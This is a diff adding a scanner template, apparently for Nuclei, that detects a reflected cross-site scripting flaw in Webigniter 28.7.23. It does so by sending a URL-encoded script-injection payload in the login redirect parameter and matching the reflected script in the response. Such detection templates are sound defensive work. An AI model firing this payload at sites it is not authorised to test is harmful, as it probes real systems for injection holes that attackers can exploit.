@@ -1,0 +1,29 @@
+id: webigniter-xss
+info:
+  name: Webigniter 28.7.23 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - webigniter
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/cms/login?redirect=cmsycsz3%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2fscript>bn76w'
+  - '{{BaseURL}}/login?redirect=cmsycsz3%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2fscript>bn76w'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - Webigniter
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
